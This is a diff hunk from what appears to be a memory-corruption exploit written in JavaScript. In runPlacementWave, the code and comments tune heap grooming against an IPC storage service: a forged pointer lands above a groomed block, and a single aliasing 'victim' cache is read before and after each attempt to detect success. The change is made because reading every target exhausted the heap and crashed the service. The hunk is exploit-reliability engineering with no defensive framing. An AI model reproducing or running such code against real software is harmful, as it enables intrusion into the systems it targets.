@@ -1840,19 +1840,18 @@ async function runPlacementWave({readerSession, packet, arena, block, prepared})
      * `before` is taken on a quiet heap.
      */
     /*
-     * Every storage is read, not just the one opened at arming: the block the forged way lands
-     * on belongs to whichever storage was carved where the tail points, and reading a single
-     * handle turns a hit on any other one into a miss. The targets are the storages that can
-     * alias -- their entry caches are what the grooming places directly above P, and the
-     * candidate's cache was allocated before the shaping, far above the landing zone. The
-     * targets are domain objects, so their reads go through the arena session's table: the
-     * session-form ipcStorageRead cannot address a domain id, which is why the 11-handle era
-     * read "corrupted" -- those ten reads never left the payload.
+     * One victim, two reads. The first target's entry cache is the lowest 0x1B30 carve of
+     * step 6, which the grooming places directly above P, so the aim's header lands in it:
+     * reading it before and after each attempt is the whole verdict. Reading every target
+     * cost the sweep its heap -- each successful read pins a block the previous attempt's
+     * flush had released, and twenty-two reads an attempt drained the ~1 MiB the wave
+     * leaves free until the service died mid-sweep (measured 2026-12-08). The candidate
+     * stays out of the set entirely: its cache was allocated before the shaping, far above
+     * the landing zone, so it can only ever read "original".
      */
     const readbackTargets = prepared ? prepared.readbackTargets || [] : [];
-    const readbackEntries = prepared
-        ? prepared.readbackHandles.map(handle => ({session: 0, object: handle}))
-            .concat(readbackTargets.map(object => ({session: arena.session, object})))
+    const readbackEntries = readbackTargets.length > 0
+        ? [{session: arena.session, object: readbackTargets[0]}]
         : [];
     const readbackBefore = readbackEntries.length > 0
         ? readbackEntries.map(entry => measureStorageReadback(entry, prepared.readbackBufs))
@@ -1862,12 +1861,10 @@ async function runPlacementWave({readerSession, packet, arena, block, prepared})
         sampleFree(readerSession, packet);
     }
 
-    note("7 readback: storages=" + readbackEntries.length +
-        " targets=" + readbackTargets.length +
-        " first=" + (readbackBefore ? readbackBefore[0].control : "?") +
-        " alias=" + (readbackBefore ? readbackBefore[0].alias : "?") +
-        " target0=" + (readbackBefore && readbackBefore.length > 1
-        ? String(readbackBefore[1].control) + "/" + String(readbackBefore[1].alias) : "?"));
+    note("7 readback: victims=" + readbackEntries.length +
+        " of " + readbackTargets.length + " target0=" +
+        (readbackBefore
+            ? String(readbackBefore[0].control) + "/" + String(readbackBefore[0].alias) : "?"));
 
     const before = sampleFree(readerSession, packet);
 
